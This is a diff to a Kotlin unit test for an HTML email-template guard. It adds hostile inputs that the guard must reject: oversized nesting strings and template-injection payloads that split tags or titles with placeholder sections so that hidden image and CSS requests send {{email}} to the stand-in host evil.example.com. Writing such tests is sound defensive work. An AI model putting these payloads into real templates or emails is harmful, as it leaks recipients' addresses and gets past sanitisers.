@@ -60,7 +60,8 @@ class ActiveContentGuardTest :
                 "<HTML onclick=alert(1)>",
                 "<p>x</p><!-- the rest of the page",
                 "<img alt=\"the rest of the page",
-                "<b>".repeat(5000) + "x"
+                "<b>".repeat(4000) + "x",
+                (0..39).joinToString("") { "<b a$it>" } + "<p>x".repeat(16_000)
             )
         }
 
@@ -86,7 +87,12 @@ class ActiveContentGuardTest :
                 "<style>p{background:url(//evil.example.com/{{email}})}</style>",
                 "<!--[if mso]><img src=\"//evil.example.com/{{email}}\"><![endif]-->",
                 "<img alt=\"{{#email}}\" src=\"//evil.example.com\">",
-                "<img src='//evil.example.com/?{{email}}"
+                "<img src='//evil.example.com/?{{email}}",
+                "<{{#webName}}{{/webName}}img src=\"//evil.example.com/{{email}}\">",
+                "<{{senderAddress}}img src=\"//evil.example.com/{{email}}\">",
+                "<title></ti{{#webName}}{{/webName}}tle><img src=\"//evil.example.com/{{email}}\"></title>",
+                "{{#a}}<title>{{/a}}<img src=\"//evil.example.com/{{email}}\">{{#a}}</title>{{/a}}",
+                "{{token{{#webName}}{{/webName}}Url}}"
             ).forEach { withClue(it) { shouldThrow<ToolInputException> { guard.requireSafeEmail("", it) } } }
             val current = "<a href=\"https://example.com/?u={{email}}\">x</a>"
             shouldNotThrowAny { guard.requireSafeEmail(current, "<h1>New</h1>$current") }
